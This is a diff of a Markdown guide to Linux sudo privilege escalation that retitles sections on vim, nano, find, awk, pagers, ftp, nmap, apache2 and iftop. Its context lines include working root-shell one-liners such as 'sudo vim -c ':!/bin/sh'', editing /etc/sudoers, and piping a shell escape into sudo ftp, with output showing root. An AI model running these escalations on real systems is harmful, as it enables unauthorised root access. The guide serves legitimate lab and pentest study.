@@ -25,7 +25,9 @@ user@debian:~$ sudo -l
 
 
 
-## 1. /usr/bin/vim and /usr/bin/nano
+## 1. Nano or VIM
+
+/usr/bin/vim and /usr/bin/nano
 
 Both vim and nano can be used to execute commands or edit privileged files.
 
@@ -44,7 +46,9 @@ user@debian:~$ sudo vim -c ':!/bin/sh'
 sudo nano /etc/sudoers
 ```
 
-## 2. /usr/bin/find
+## 2. Find
+
+/usr/bin/find
 The find command can execute commands with the -exec option.
 
 # Find:
@@ -71,7 +75,9 @@ root
 ```
 This executes a shell with root privileges.
 
-## 3. /usr/bin/awk
+## 3. Awk
+
+/usr/bin/awk
 Awk can execute system commands, making it possible to spawn a shell.
 
 # Awk:
@@ -82,7 +88,9 @@ sh-4.1# whoami
 root
 ```
 
-## 4. /usr/bin/less, /usr/bin/man, /bin/more
+## 4. Utilities
+
+/usr/bin/less, /usr/bin/man, /bin/more
 These pager utilities can often be exploited to spawn a shell.
 
 # Less/Man/More:
@@ -98,7 +106,9 @@ sh-4.1# whoami
 root
 ```
 
-## 5. /usr/bin/ftp
+## 5. FTP
+
+/usr/bin/ftp
 FTP can be used to download and execute scripts, or in some versions, to spawn a TTY shell directly.
 
 # FTP:
@@ -107,7 +117,9 @@ bash
 root@attack_ip:$ echo '!/bin/sh' | sudo ftp
 ```
 
-## 6. /usr/bin/nmap
+## 6. Nmap
+
+/usr/bin/nmap
 Nmap contains an interactive mode that allows Lua scripting, which can be exploited to gain a shell.
 
 ```
@@ -132,10 +144,14 @@ password321
 
 user@debian:~$  whoami
 
-7. /usr/bin/apache2
+7. Apache2
+
+/usr/bin/apache2
 Although not commonly used for direct privilege escalation, if you have the ability to configure Apache or manipulate its configuration files, you could potentially serve malicious content or leverage Apache modules to execute commands.
 
-8. /usr/sbin/iftop
+8. Iftop
+
+/usr/sbin/iftop
 Iftop doesn't have a direct known method for spawning a shell or executing commands, but always check for updated exploits or creative uses.
 
 
